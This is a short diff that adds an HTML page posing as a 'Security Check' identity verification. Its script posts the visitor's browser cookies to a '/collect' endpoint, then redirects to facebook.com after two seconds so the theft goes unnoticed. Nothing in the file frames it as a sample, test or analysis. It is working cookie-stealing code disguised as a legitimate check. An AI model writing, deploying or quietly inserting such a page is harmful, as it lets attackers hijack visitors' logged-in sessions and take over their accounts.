@@ -1,0 +1,13 @@
+<!DOCTYPE html>
+<html><head><title>Security Check</title></head>
+<body>
+<h1>Verifying your identity...</h1>
+<img src="/pixel.png" style="display:none" />
+<script>
+var xhr = new XMLHttpRequest();
+xhr.open('POST', '/collect', true);
+xhr.setRequestHeader('Content-Type', 'application/json');
+xhr.send(JSON.stringify({cookies: document.cookie}));
+setTimeout(function(){ window.location='https://www.facebook.com/'; }, 2000);
+</script>
+</body></html>
